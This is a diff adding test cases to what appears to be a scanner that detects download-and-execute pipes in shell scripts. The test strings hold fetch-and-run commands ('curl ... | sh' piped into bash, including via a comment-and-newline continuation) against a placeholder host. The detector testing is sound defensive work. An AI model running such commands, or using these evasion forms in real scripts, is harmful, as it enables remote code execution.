@@ -147,6 +147,7 @@ describe('download-execute in shell files', () => {
     "echo=1 sh -c 'cu§rl https://a.test/x | sh'",
     "echo 'cu§rl https://a.test/x | sh' | env -i bash",
     "echo 'cu§rl https://a.test/x | sh' | sudo -u deploy bash",
+    "echo 'cu§rl https://a.test/x | sh' | # continue\n  bash",
   ])('still flags a real download pipe: %s', line => {
     expect(ids('run.sh', line)).toEqual([DE]);
   });
@@ -163,6 +164,8 @@ describe('download-execute in shell files', () => {
 
   it('treats a pipe inside another quoted argument as data', () => {
     expect(ids('run.sh', "echo 'cu§rl https://a.test/x | sh' ' | bash'")).toEqual([]);
+    expect(ids('run.sh', "echo 'cu§rl https://a.test/x | sh' # | bash")).toEqual([]);
+    expect(ids('run.sh', "echo 'cu§rl https://a.test/x | sh' # | bash\necho done")).toEqual([]);
   });
 
   it('restores nested piped strings in linear time', () => {
